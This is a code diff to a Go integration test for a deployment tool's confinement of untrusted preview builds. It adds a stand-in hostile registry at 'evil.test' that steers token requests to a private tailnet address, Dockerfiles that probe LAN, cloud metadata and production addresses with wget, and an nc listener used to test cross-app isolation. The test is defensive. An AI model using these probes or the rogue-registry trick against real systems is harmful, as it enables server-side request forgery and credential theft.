@@ -4,7 +4,7 @@
 // untrusted build can reach, measured from inside them.
 //
 // The fixture is a disposable docker-in-docker container, so the host's own
-// firewall is never touched. It needs curl, bash, python3, GNU grep, iproute2 and
+// firewall is never touched. It needs curl, bash, openssl, python3, GNU grep, iproute2 and
 // util-linux in the container, and a second container on its network (the
 // "LAN") answering HTTP on port 80:
 //
@@ -12,7 +12,7 @@
 //	docker run -d --name pvpeer --network pvlan alpine:3.24 sh -c \
 //	  'apk add -q busybox-extras; mkdir /w; echo lan >/w/index.html; httpd -f -p 80 -h /w'
 //	docker run -d --privileged --name pvdind --network pvlan -e DOCKER_TLS_CERTDIR= docker:29-dind dockerd
-//	docker exec pvdind apk add -q curl bash python3 grep util-linux iproute2 busybox-extras
+//	docker exec pvdind apk add -q curl bash openssl python3 grep util-linux iproute2 busybox-extras
 //	TEPLOY_PREVIEW_DIND=pvdind TEPLOY_PREVIEW_LAN=<pvpeer's IP> \
 //	  go test -tags integration -run TestConfinementIntegration -v ./internal/preview
 package preview
@@ -95,6 +95,10 @@ ip link del tailscale0 2>/dev/null; ip netns del peer 2>/dev/null; ip netns add 
 ip addr add 100.101.1.1/24 dev tailscale0; ip addr add 169.254.169.1/24 dev tailscale0; ip link set tailscale0 up
 ip -n peer addr add 100.101.1.2/24 dev p0; ip -n peer addr add 169.254.169.254/24 dev p0; ip -n peer link set p0 up; ip -n peer route add default via 100.101.1.1
 ip netns exec peer busybox-extras httpd -p 80 -h /srv/www
+ip link del wan0 2>/dev/null; ip link add wan0 type veth peer name w0 netns peer; ip addr add 198.51.100.1/24 dev wan0; ip link set wan0 up
+ip -n peer addr add 198.51.100.2/24 dev w0; ip -n peer addr add 203.0.113.10/32 dev w0; ip -n peer link set w0 up; ip -n peer route replace default via 198.51.100.1
+ip route replace 203.0.113.0/24 via 198.51.100.2
+echo 0 > /proc/sys/net/bridge/bridge-nf-call-iptables; echo 0 > /proc/sys/net/bridge/bridge-nf-call-ip6tables
 iptables -C FORWARD -o tailscale0 -j ACCEPT 2>/dev/null || iptables -I FORWARD 1 -o tailscale0 -j ACCEPT`)
 	prod := sh(`docker inspect -f '{{.NetworkSettings.Networks.teploy.IPAddress}}' prod`)
 	gateway := sh(`docker network inspect teploy --format '{{(index .IPAM.Config 0).Gateway}}'`)
@@ -138,6 +142,7 @@ iptables -C FORWARD -o tailscale0 -j ACCEPT 2>/dev/null || iptables -I FORWARD 1
 		"a LAN address":              "http://" + lan,
 		"a tailnet peer":             "http://100.101.1.2",
 		"the metadata address":       "http://169.254.169.254",
+		"a public neighbor":          "http://198.51.100.2",
 		"a production app":           "http://" + prod,
 		"the host's gateway":         "http://" + gateway + ":8099",
 		"the host's LAN address":     "http://" + hostLAN + ":8099",
@@ -152,6 +157,22 @@ iptables -C FORWARD -o tailscale0 -j ACCEPT 2>/dev/null || iptables -I FORWARD 1
 		if !ok && what != "Caddy via the host" {
 			t.Errorf("control: an open preview cannot reach %s (%s); the fixture proves nothing", what, private[what])
 		}
+	}
+
+	// First use by several apps at once.
+	var wg sync.WaitGroup
+	for range 4 {
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			if err := previewnet.New(e, "docker").Ensure(ctx, previewnet.Public); err != nil {
+				t.Errorf("concurrent first use: %v", err)
+			}
+		}()
+	}
+	wg.Wait()
+	if left := sh(`docker network ls --format '{{.Name}}' | grep probe || true`); left != "" {
+		t.Errorf("probe networks left behind: %s", left)
 	}
 
 	a := deploy("a", "fixture:1", "v1", "")
@@ -206,31 +227,138 @@ iptables -C FORWARD -o tailscale0 -j ACCEPT 2>/dev/null || iptables -I FORWARD 1
 	sh("iptables -t mangle -D FORWARD -j ACCEPT")
 
 	// Build steps: the same walls, and the image is on the server after.
-	probe := "wget -q -T 3 -O /dev/null "
-	dockerfile := "FROM alpine:3.24\nRUN " + probe + "http://example.com\nRUN rm -f /hit; "
-	for _, url := range []string{"http://" + lan, "http://100.101.1.2", "http://169.254.169.254", "http://" + prod, "http://" + hostLAN + ":8099", "http://" + gateway + ":8099"} {
-		dockerfile += "(" + probe + url + " && echo " + url + " >> /hit) & "
-	}
-	dockerfile += "wait; ! cat /hit\n"
-	if err := e.Upload(ctx, strings.NewReader(dockerfile), "/srv/ctx/Dockerfile", "644"); err != nil {
-		t.Fatal(err)
-	}
-	var log bytes.Buffer
-	for _, v := range []string{"one", "two"} { // the second finds the builder running
-		tag, err := build.NewBuilder(e, &log).BuildUntrusted(ctx, build.BuildConfig{App: "myapp", Version: v, Mode: build.ModeDockerfile, BuildDir: "/srv/ctx"})
-		if err != nil {
-			t.Fatalf("untrusted build: %v\n%s", err, log.String())
+	buildApp := func(ex ssh.Executor, app, dockerfile string) (string, error) {
+		dir := "/deployments/" + app + "/ctx"
+		if err := e.Upload(ctx, strings.NewReader(dockerfile), dir+"/Dockerfile", "644"); err != nil {
+			t.Error(err)
 		}
-		sh("docker image inspect " + tag)
+		var log bytes.Buffer
+		tag, err := build.NewBuilder(ex, &log).BuildUntrusted(ctx, build.BuildConfig{App: app, Version: "v", Mode: build.ModeDockerfile, BuildDir: dir})
+		if err == nil {
+			_, err = e.Run(ctx, "docker image inspect "+tag)
+		}
+		return log.String(), err
 	}
-	if out, err := e.Run(ctx, "docker build -q --no-cache /srv/ctx"); err == nil {
+	probe := "wget -q -T 3 -O /dev/null "
+	walls := "FROM alpine:3.24\nRUN " + probe + "http://example.com\nRUN rm -f /hit; "
+	for _, url := range []string{"http://" + lan, "http://100.101.1.2", "http://169.254.169.254", "http://198.51.100.2", "http://" + prod, "http://" + hostLAN + ":8099", "http://" + gateway + ":8099"} {
+		walls += "(" + probe + url + " && echo " + url + " >> /hit) & "
+	}
+	walls += "wait; ! cat /hit\n"
+	if log, err := buildApp(e, "walls", walls); err != nil {
+		t.Errorf("untrusted build: %v\n%s", err, log)
+	}
+	if out, err := e.Run(ctx, "docker build -q --no-cache /deployments/walls/ctx"); err == nil {
 		t.Errorf("control: the ordinary builder is refused too, so the build proves nothing: %s", out)
 	}
 
+	// Two apps at once: neither sees the other's cache mounts or a listener
+	// on the builder's loopback. The app itself finds its cache again.
+	const cacheMount = "FROM alpine:3.24\nARG N=%s\nRUN --mount=type=cache,id=shared,target=/c "
+	planter := fmt.Sprintf(cacheMount, "1") + "echo planted > /c/x; (while true; do echo hi | nc -l -p 9999; done &) ; sleep 10\n"
+	victim := fmt.Sprintf(cacheMount, "2") + "for i in 1 2 3 4 5 6 7 8; do ! nc -w 1 127.0.0.1 9999 </dev/null || exit 1; sleep 1; done; ! cat /c/x\n"
+	for app, dockerfile := range map[string]string{"planter": planter, "victim": victim} {
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			if log, err := buildApp(e, app, dockerfile); err != nil {
+				t.Errorf("concurrent build of %s: %v\n%s", app, err, log)
+			}
+		}()
+	}
+	wg.Wait()
+	if log, err := buildApp(e, "victim", fmt.Sprintf(cacheMount, "3")+"! cat /c/x\n"); err != nil {
+		t.Errorf("another app's cache reached this one: %v\n%s", err, log)
+	}
+	if log, err := buildApp(e, "planter", fmt.Sprintf(cacheMount, "4")+"cat /c/x\n"); err != nil {
+		t.Errorf("an app lost its own cache: %v\n%s", err, log)
+	}
+	if left := sh("docker ps -aq --filter label=teploy.role=preview-builder"); left != "" {
+		t.Errorf("builders left running: %s", left)
+	}
+
+	// A killed build's builder, a pruned network and a stale cache volume do
+	// not stop the next build, and are gone after it.
+	sh(`docker run -d --name teploy-preview-builder-dead --label teploy.role=preview-builder fixture:1
+docker volume create --label teploy.role=preview-build-cache teploy-preview-cache-gone
+touch -d '2020-01-01 00:00' /deployments/victim/.preview-build /deployments/walls/.preview-build
+docker rm -f teploy-preview-builder 2>/dev/null; docker network rm teploy-preview-build`)
+	if log, err := buildApp(e, "planter", "FROM alpine:3.24\nRUN true\n"); err != nil {
+		t.Errorf("build after a crash and a network prune: %v\n%s", err, log)
+	}
+	if left := sh(`docker ps -aq --filter label=teploy.role=preview-builder; docker volume ls -q --filter label=teploy.role=preview-build-cache`); left != "teploy-preview-cache-planter" {
+		t.Errorf("leftovers after the next build: %q", left)
+	}
+
+	// A hostile registry names a private address as its token service. Nobody
+	// may fetch it on the branch's behalf, nor hand over the answer.
+	sh(hostileRegistry)
+	if log, err := buildApp(registryExecutor{e}, "hostile", "FROM evil.test/x:1\n"); err == nil {
+		t.Error("the hostile registry served an image; the fixture proves nothing")
+	} else if seen := sh("cat /srv/evil/log"); !strings.Contains(seen, "registry") || strings.Contains(seen, "token-service") || strings.Contains(seen, "Bearer") {
+		t.Errorf("hostile registry: want only plain registry requests, got:\n%s\nbuild: %s", seen, log)
+	}
+	// Control: buildx on the server does exactly that.
+	sh(": > /srv/evil/log")
+	out, _ := e.Run(ctx, hostBuildx)
+	if seen := sh("cat /srv/evil/log"); !strings.Contains(seen, "token-service") || !strings.Contains(seen, "Bearer private-answer") {
+		t.Errorf("control: buildx on the server did not leak the token; the fixture proves nothing:\n%s\n%s", seen, out)
+	}
+	sh("docker buildx rm ctl; docker rm -f ctl; true")
+
+	// None of it switched filtering on for the server's other bridges.
+	if v := sh("cat /proc/sys/net/bridge/bridge-nf-call-iptables /proc/sys/net/bridge/bridge-nf-call-ip6tables"); v != "0\n0" {
+		t.Errorf("global bridge filtering is now %q, want it left at 0", v)
+	}
+
 	// A stopped daemon brings back nothing confined: restart policies.
-	for _, c := range []string{a, b, none, "teploy-preview-builder"} {
+	for _, c := range []string{a, b, none} {
 		if p := sh("docker inspect -f '{{.HostConfig.RestartPolicy.Name}}' " + c); p != "no" {
 			t.Errorf("%s would restart by itself (policy %q) with no rules in force", c, p)
 		}
 	}
 }
+
+// registryExecutor gives the builder container, and nothing else, the
+// fixture's name and CA for the hostile registry.
+type registryExecutor struct{ dindExecutor }
+
+const builderFixture = " --add-host evil.test:203.0.113.10 -v /srv/evil/cert.pem:/etc/ssl/certs/ca-certificates.crt:ro "
+
+func (e registryExecutor) RunStream(ctx context.Context, cmd string, o, w io.Writer) error {
+	return e.dindExecutor.RunStream(ctx, strings.Replace(cmd, " --privileged ", " --privileged"+builderFixture, 1), o, w)
+}
+
+// hostileRegistry answers on a public address (203.0.113.10, behind wan0) and
+// points at a token service on the tailnet.
+const hostileRegistry = `mkdir -p /srv/evil; cd /srv/evil; : > log
+openssl req -x509 -newkey rsa:2048 -nodes -days 2 -subj /CN=evil.test -addext subjectAltName=DNS:evil.test -keyout key.pem -out cert.pem 2>/dev/null
+cat > s.py <<'PY'
+import http.server, ssl, threading
+def serve(addr, port, name, tls):
+    class H(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            open('/srv/evil/log', 'a').write(name + ' ' + self.path + ' ' + self.headers.get('Authorization', '-') + chr(10))
+            body = b'{"token":"private-answer"}'
+            self.send_response(401 if tls else 200)
+            if tls: self.send_header('WWW-Authenticate', 'Bearer realm="http://100.101.1.2:81/token",service="x"')
+            self.send_header('Content-Type', 'application/json'); self.send_header('Content-Length', str(len(body))); self.end_headers()
+            if self.command != 'HEAD': self.wfile.write(body)
+        do_HEAD = do_GET; do_POST = do_GET
+        def log_message(self, *a): pass
+    s = http.server.ThreadingHTTPServer((addr, port), H)
+    if tls:
+        c = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER); c.load_cert_chain('cert.pem', 'key.pem'); s.socket = c.wrap_socket(s.socket, server_side=True)
+    threading.Thread(target=s.serve_forever).start()
+serve('203.0.113.10', 443, 'registry', True)
+serve('100.101.1.2', 81, 'token-service', False)
+PY
+ip netns exec peer python3 s.py >/dev/null 2>&1 &
+for i in $(seq 50); do curl -s -o /dev/null http://100.101.1.2:81/ready && curl -sk -o /dev/null https://203.0.113.10/ready && break; sleep 0.2; done; : > /srv/evil/log`
+
+// hostBuildx is the same build with the client on the server, over the same
+// confined network.
+const hostBuildx = `docker run -d --name ctl --privileged --network teploy-preview-build --dns 1.1.1.1` + builderFixture + `moby/buildkit:v0.35.2 >/dev/null
+for i in $(seq 60); do docker exec ctl buildctl debug workers >/dev/null 2>&1 && break; sleep 0.5; done
+docker buildx create --name ctl --driver remote docker-container://ctl
+docker buildx build --builder ctl /deployments/hostile/ctx 2>&1`
